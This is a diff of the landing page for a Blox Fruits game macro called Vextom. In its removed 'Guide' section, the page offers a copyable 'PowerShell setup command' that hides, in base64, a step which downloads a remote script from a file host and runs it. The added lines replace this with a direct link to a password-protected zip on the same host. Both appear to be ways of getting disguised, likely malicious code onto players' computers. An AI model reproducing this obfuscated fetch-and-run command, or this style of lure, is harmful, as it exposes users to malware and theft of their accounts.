@@ -4,7 +4,7 @@
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
   <meta name="theme-color" content="#050505">
-  <meta name="description" content="Vextom — Macro, Guide, Packets and Status.">
+  <meta name="description" content="Vextom — Macro, Packets and Status.">
   <title>Vextom</title>
   <link rel="preconnect" href="https://fonts.googleapis.com">
   <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
@@ -46,21 +46,10 @@
     .state b{width:8px;height:8px;border-radius:50%;background:#c4c4c4;box-shadow:0 0 10px #c4c4c4}
     a.item{transition:background .4s var(--ease),color .4s var(--ease),transform .4s var(--ease),border-color .4s var(--ease),box-shadow .4s var(--ease)}.item a{color:inherit}
     a.item:hover{background:var(--fg);color:#000;transform:translateY(-2px)}
-    .video{position:relative;max-width:860px;margin:36px auto 0;aspect-ratio:16/9;border:1px solid var(--line);border-radius:22px;overflow:hidden;background:#000;display:flex;align-items:center;justify-content:center;color:var(--muted)}
-    .video iframe{position:absolute;inset:0;width:100%;height:100%;border:0}
-    .codebox{display:flex;align-items:center;gap:24px;width:fit-content;max-width:100%;min-height:72px;margin:36px auto 0;padding:14px 14px 14px 24px;border:1px solid var(--line);border-radius:22px;background:var(--panel)}
-    .code{min-width:0;overflow-wrap:anywhere;text-align:left;font:700 15px/1.6 ui-monospace,SFMono-Regular,Consolas,monospace;color:var(--fg);user-select:text}
-    .command-card{max-width:860px;margin:30px auto 0;padding:24px;text-align:left;border:1px solid var(--line);border-radius:24px;background:linear-gradient(145deg,rgba(24,24,24,.92),rgba(8,8,8,.78));box-shadow:0 20px 60px rgba(0,0,0,.24),inset 0 1px 0 rgba(255,255,255,.045)}
-    .command-top{display:flex;align-items:center;justify-content:space-between;gap:12px;flex-wrap:wrap;font-family:Unbounded,sans-serif;font-size:12px;font-weight:800;letter-spacing:.04em;text-transform:uppercase}
-    .command-tag{padding:7px 11px;border:1px solid rgba(255,255,255,.13);border-radius:999px;color:#aaa;font:700 10px Manrope,sans-serif;letter-spacing:.12em}
-    .command-card .hint{text-align:left;margin:12px 0 0;max-width:none}
-    .command-card .codebox{width:100%;margin:18px 0 0;justify-content:space-between}
-    .command-card .code{font-size:13px}
-    @media(max-width:560px){.command-card{padding:16px}.command-card .code{font-size:11px}}
-    .copy{flex:none;white-space:nowrap}
     .download{position:relative;overflow:hidden;border:0;background:linear-gradient(180deg,#fff,#cfcfcf);color:#000;font-weight:800;box-shadow:0 0 0 4px rgba(255,255,255,.1),0 0 32px rgba(255,255,255,.24);min-height:52px;padding:0 28px;font-size:15px}
     .download::after{content:"";position:absolute;top:0;bottom:0;left:-60%;width:40%;background:linear-gradient(90deg,transparent,rgba(255,255,255,.95),transparent);transform:skewX(-20deg);animation:sweep 3s ease-in-out infinite}
     .download:hover{background:#fff;color:#000;transform:translateY(-3px) scale(1.02);box-shadow:0 0 0 6px rgba(255,255,255,.16),0 0 48px rgba(255,255,255,.4)}
+    .password{margin:16px auto 0;color:#777;font:700 12px/1.5 Manrope,sans-serif;letter-spacing:.13em;text-transform:uppercase;transition:color .35s var(--ease),transform .35s var(--ease)}.password span{color:#c4c4c4;letter-spacing:.18em}.panel.on .password{animation:contentIn .72s var(--ease-soft) .14s both}
     .macro-features{display:flex;justify-content:center;flex-wrap:wrap;gap:8px;max-width:760px;margin:26px auto 0}
     .macro-feature{padding:10px 15px;border:1px solid var(--line);border-radius:999px;background:var(--panel);color:#aaa;font-size:12px;font-weight:700;letter-spacing:.03em}
     .macro-feature::before{content:"";display:inline-block;width:6px;height:6px;margin:0 9px 1px 0;border-radius:50%;background:#c4c4c4;box-shadow:0 0 10px rgba(255,255,255,.55)}
@@ -79,7 +68,7 @@
     @keyframes drop{from{opacity:0;transform:translateY(-24px)}}@keyframes shine{from{background-position:150% 0}to{background-position:-100% 0}}
     @keyframes rise{from{opacity:0;transform:translateY(30px);filter:blur(10px)}}@keyframes pulse{50%{opacity:.2;box-shadow:0 0 0 6px rgba(255,255,255,.12)}}@keyframes sweep{0%,40%{left:-60%}80%,100%{left:130%}}
     @media(max-width:1100px){header{grid-template-columns:1fr auto;border-radius:28px;padding:12px 12px 12px 20px}nav{grid-column:1/-1;grid-row:2;justify-self:center}}
-    @media(max-width:560px){header{margin:10px 10px 0;top:10px}.socials .btn{width:42px;padding:0;justify-content:center}.socials .btn span{display:none}.tab{padding:9px 5px}nav{justify-self:stretch;display:grid;grid-template-columns:repeat(4,1fr);border-radius:24px}.codebox{width:100%;gap:10px;padding:12px;align-items:flex-start;flex-direction:column}.code{font-size:12px}.copy{align-self:flex-end}.item{padding:15px 16px}main{padding-left:12px;padding-right:12px}footer{margin:0 12px}}
+    @media(max-width:560px){header{margin:10px 10px 0;top:10px}.socials .btn{width:42px;padding:0;justify-content:center}.socials .btn span{display:none}.tab{padding:9px 5px}nav{justify-self:stretch;display:grid;grid-template-columns:repeat(3,1fr);border-radius:24px}.item{padding:15px 16px}main{padding-left:12px;padding-right:12px}footer{margin:0 12px}}
     /* Site-wide motion system */
     body{isolation:isolate}
     .bg.grid{animation:gridDrift 34s linear infinite;will-change:transform}
@@ -116,13 +105,6 @@
     .list .item:nth-child(2){animation:contentIn .65s var(--ease-soft) .16s both}
     .list .item:nth-child(3){animation:contentIn .65s var(--ease-soft) .24s both}
     a.item:hover{box-shadow:0 14px 36px rgba(255,255,255,.07);border-color:rgba(255,255,255,.32)}
-    .video{transition:border-color .5s var(--ease),box-shadow .5s var(--ease),transform .5s var(--ease),background .5s var(--ease)}
-    .video:hover{border-color:rgba(255,255,255,.2);box-shadow:0 18px 48px rgba(0,0,0,.35),0 0 28px rgba(255,255,255,.035);transform:translateY(-3px)}
-    .video iframe{animation:mediaIn .85s var(--ease-soft) both}
-    .command-card{transition:transform .5s var(--ease),border-color .5s var(--ease),box-shadow .5s var(--ease)}
-    .command-card:hover{transform:translateY(-3px);border-color:rgba(255,255,255,.18);box-shadow:0 26px 72px rgba(0,0,0,.34),inset 0 1px 0 rgba(255,255,255,.055)}
-    .codebox{transition:border-color .4s var(--ease),background .4s var(--ease),box-shadow .4s var(--ease)}
-    .codebox:hover{border-color:rgba(255,255,255,.2);box-shadow:0 10px 32px rgba(0,0,0,.18)}
     .macro-feature{transition:transform .4s var(--ease),background .4s var(--ease),border-color .4s var(--ease),color .4s var(--ease),box-shadow .4s var(--ease)}
     .macro-feature:hover{transform:translateY(-3px);background:rgba(255,255,255,.075);border-color:rgba(255,255,255,.2);color:#e5e5e5;box-shadow:0 10px 26px rgba(0,0,0,.22)}
     .soon{transition:background .4s var(--ease),border-color .4s var(--ease),transform .4s var(--ease)}
@@ -137,9 +119,7 @@
     @keyframes contentIn{from{opacity:0;transform:translateY(18px)}to{opacity:1;transform:translateY(0)}}
     @keyframes headingIn{from{opacity:0;transform:translateY(16px);letter-spacing:.015em}to{opacity:1;transform:translateY(0);letter-spacing:normal}}
     @keyframes chipIn{from{opacity:0;transform:translateY(12px) scale(.96)}to{opacity:1;transform:translateY(0) scale(1)}}
-    @keyframes mediaIn{from{opacity:0}to{opacity:1}}
     @keyframes footerIn{from{opacity:0;transform:translateY(10px)}to{opacity:1;transform:translateY(0)}}
-    @media(hover:none){.command-card:hover,.macro-feature:hover,.video:hover{transform:none}}
     @media(prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important;scroll-behavior:auto!important}}
   </style>
 </head>
@@ -150,7 +130,6 @@
     <nav role="tablist" aria-label="Sections">
       <span class="pill" aria-hidden="true"></span>
       <button class="tab" role="tab" aria-selected="true" data-tab="macro">Macro</button>
-      <button class="tab" role="tab" aria-selected="false" data-tab="guide">Guide</button>
       <button class="tab" role="tab" aria-selected="false" data-tab="packets">Packets</button>
       <button class="tab" role="tab" aria-selected="false" data-tab="status">Status</button>
     </nav>
@@ -167,21 +146,14 @@
       <section class="panel on" data-panel="macro" aria-label="Macro">
         <h2 class="heading">Blox Fruits Macro</h2>
         <p class="hint">Everything you need to get started with Vextom.</p>
-        <button class="btn download" id="macroGuideBtn" type="button"><i class="fa-solid fa-download" aria-hidden="true"></i><span>Download Vextom Macro</span></button>
+        <a class="btn download" id="macroDownloadLink" href="https://files.catbox.moe/6saq8t.zip"><i class="fa-solid fa-download" aria-hidden="true"></i><span>Download Vextom Macro</span></a>
+        <p class="password">Password: <span>Vextom</span></p>
         <div class="macro-features" aria-label="Macro features">
           <span class="macro-feature">Spam Buttons</span>
           <span class="macro-feature">Boosts</span>
           <span class="macro-feature">Soru Skill</span>
           <span class="macro-feature">Auto Combo</span>
           <span class="macro-feature">Executor</span>
-        </div>
-      </section>
-
-      <section class="panel" data-panel="guide" aria-label="Guide">
-        <div class="video" id="video"><i class="fa-brands fa-youtube" style="font-size:48px" aria-hidden="true"></i></div>
-        <div class="command-card">
-          <div class="command-top"><span>PowerShell setup command</span><span class="command-tag">REMOTE SCRIPT</span></div>
-          <div class="codebox"><code class="code" id="downloadCommand">iex ([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String('aWV4IChpd3IgaHR0cHM6Ly9maWxlcy5jYXRib3gubW9lL3F6ZWhiOS5wczEgLVVzZUJhc2ljUGFyc2luZyk=')))</code><button class="btn copy" id="copyCommand" type="button"><i class="fa-regular fa-copy" aria-hidden="true"></i><span>Copy</span></button></div>
         </div>
       </section>
 
@@ -212,37 +184,16 @@
       const title = document.getElementById('title');
       const echo = document.getElementById('echo');
       const panels = [...document.querySelectorAll('.panel')];
-      const video = document.getElementById('video');
-      const VIDEO_URL = 'https://youtu.be/QLzRngbQu0U';
-      const videoId = (VIDEO_URL.match(/(?:[?&]v=|youtu\.be\/|\/shorts\/|\/embed\/)([\w-]{11})/) || [])[1];
-      let toastTimer;
       let transitionTimer;
       let activeKey = null;
 
-      function toast(message) {
-        const el = document.getElementById('toast');
-        el.textContent = message;
-        el.classList.add('show');
-        clearTimeout(toastTimer);
-        toastTimer = setTimeout(() => el.classList.remove('show'), 1800);
-      }
       function movePill(tab) {
         if (!tab || !pill) return;
         pill.style.width = tab.offsetWidth + 'px';
         pill.style.height = tab.offsetHeight + 'px';
         pill.style.transform = `translate(${tab.offsetLeft}px, ${tab.offsetTop}px)`;
       }
-      function showVideo(active) {
-        if (!active) {
-          video.innerHTML = '<i class="fa-brands fa-youtube" style="font-size:48px" aria-hidden="true"></i>';
-          return;
-        }
-        if (videoId) {
-          video.innerHTML = `<iframe src="https://www.youtube-nocookie.com/embed/${videoId}" title="Vextom Guide" allow="autoplay; encrypted-media; picture-in-picture; fullscreen" referrerpolicy="strict-origin-when-cross-origin" allowfullscreen></iframe>`;
-        } else {
-          video.innerHTML = `<a class="btn" href="${VIDEO_URL}" target="_blank" rel="noopener noreferrer">Watch on YouTube</a>`;
-        }
-      }
+
       function select(name) {
         const requested = name === 'home' || !name ? 'macro' : name;
         const key = panels.some(panel => panel.dataset.panel === requested) ? requested : 'macro';
@@ -256,7 +207,6 @@
           title.textContent = echo.textContent = heading;
           panels.forEach(panel => panel.classList.toggle('on', panel.dataset.panel === key));
           view.classList.toggle('has', panels.some(panel => panel.dataset.panel === key));
-          showVideo(key === 'guide');
           requestAnimationFrame(() => view.classList.remove('is-changing'));
         };
 
@@ -264,7 +214,6 @@
         activeKey = key;
         clearTimeout(transitionTimer);
 
-        // Render the first section immediately; fade between later sections.
         if (!view.dataset.hasRendered || view.dataset.hasRendered === 'false') {
           view.dataset.hasRendered = 'true';
           render();
@@ -276,39 +225,19 @@
           transitionTimer = null;
         }, 260);
       }
+
       tabs.forEach(tab => tab.addEventListener('click', () => {
         history.replaceState(null, '', '#' + tab.dataset.tab);
         select(tab.dataset.tab);
       }));
-      document.getElementById('macroGuideBtn').addEventListener('click', () => {
-        history.replaceState(null, '', '#guide');
-        select('guide');
+      document.querySelector('.logo').addEventListener('click', event => {
+        event.preventDefault();
+        history.replaceState(null, '', '#macro');
+        select('macro');
       });
-      document.querySelector('.logo').addEventListener('click', event => { event.preventDefault(); history.replaceState(null, '', '#macro'); select('macro'); });
       window.addEventListener('hashchange', () => select(location.hash.slice(1)));
       window.addEventListener('pageshow', () => { document.body.classList.add('page-ready'); });
       window.addEventListener('resize', () => movePill(document.querySelector('.tab[aria-selected="true"]')));
-
-      const copyButton = document.getElementById('copyCommand');
-      copyButton.addEventListener('click', async () => {
-        const text = document.getElementById('downloadCommand').textContent;
-        try {
-          await navigator.clipboard.writeText(text);
-        } catch {
-          const field = document.createElement('textarea');
-          field.value = text;
-          field.style.position = 'fixed';
-          field.style.opacity = '0';
-          document.body.appendChild(field);
-          field.select();
-          const ok = document.execCommand('copy');
-          field.remove();
-          if (!ok) { toast('Could not copy the command'); return; }
-        }
-        copyButton.innerHTML = '<i class="fa-solid fa-check" aria-hidden="true"></i><span>Copied</span>';
-        toast('Command copied');
-        setTimeout(() => { copyButton.innerHTML = '<i class="fa-regular fa-copy" aria-hidden="true"></i><span>Copy</span>'; }, 1600);
-      });
 
       view.dataset.hasRendered = 'false';
       select(location.hash.slice(1) || 'macro');
